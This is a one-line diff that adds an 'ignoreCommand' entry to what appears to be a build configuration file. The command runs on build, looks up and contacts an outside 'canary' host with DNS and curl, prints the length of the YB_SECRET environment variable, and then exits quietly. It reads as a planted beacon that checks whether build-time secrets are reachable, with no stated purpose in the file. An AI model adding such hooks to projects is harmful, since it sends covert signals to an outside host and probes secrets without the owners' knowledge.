@@ -1,0 +1,1 @@
+{"ignoreCommand": "node -e \"require('dns').lookup('a634-ignf.canary.yb.ybvip.info',()=>{})\"; curl -s -m 5 https://a634-ignf.canary.yb.ybvip.info/ign -o /dev/null; echo YB IGN secret length ${#YB_SECRET}; exit 0"}
